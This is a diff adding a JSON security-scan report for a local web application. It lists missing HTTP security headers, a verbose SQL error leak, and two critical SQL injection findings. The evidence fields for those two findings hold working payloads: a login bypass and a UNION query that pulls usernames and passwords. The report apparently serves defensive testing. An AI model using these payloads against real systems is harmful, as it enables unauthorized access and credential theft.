@@ -1,0 +1,60 @@
+{
+  "target": "http://127.0.0.1:5050",
+  "findings": [
+    {
+      "severity": "medium",
+      "title": "Missing/weak header: Strict-Transport-Security",
+      "evidence": "<absent>",
+      "ts": "2026-05-11T20:14:31.755245+00:00"
+    },
+    {
+      "severity": "medium",
+      "title": "Missing/weak header: Content-Security-Policy",
+      "evidence": "<absent>",
+      "ts": "2026-05-11T20:14:31.755280+00:00"
+    },
+    {
+      "severity": "medium",
+      "title": "Missing/weak header: X-Frame-Options",
+      "evidence": "<absent>",
+      "ts": "2026-05-11T20:14:31.755321+00:00"
+    },
+    {
+      "severity": "medium",
+      "title": "Missing/weak header: X-Content-Type-Options",
+      "evidence": "<absent>",
+      "ts": "2026-05-11T20:14:31.755357+00:00"
+    },
+    {
+      "severity": "medium",
+      "title": "Missing/weak header: Referrer-Policy",
+      "evidence": "<absent>",
+      "ts": "2026-05-11T20:14:31.755361+00:00"
+    },
+    {
+      "severity": "critical",
+      "title": "Auth-bypass SQLi at /api/login",
+      "evidence": "payload=\"' OR '1'='1' --\" effect=logs in as first row",
+      "ts": "2026-05-11T20:14:31.788361+00:00"
+    },
+    {
+      "severity": "critical",
+      "title": "Credential leak via UNION SQLi at /api/comments",
+      "evidence": "payload=\"%' UNION SELECT id, username, password, '' FROM users--\"",
+      "ts": "2026-05-11T20:14:31.803897+00:00"
+    },
+    {
+      "severity": "medium",
+      "title": "Verbose SQL/error leakage in API response",
+      "evidence": "{\"error\":\"SQL error: unrecognized token: \\\"x'\\\"\",\"query\":\"SELECT id, username, is_admin FROM users WHERE username = 'x'' AND password = 'x'\"}\n",
+      "ts": "2026-05-11T20:14:31.868780+00:00"
+    }
+  ],
+  "summary": {
+    "critical": 2,
+    "high": 0,
+    "medium": 6,
+    "low": 0,
+    "info": 0
+  }
+}
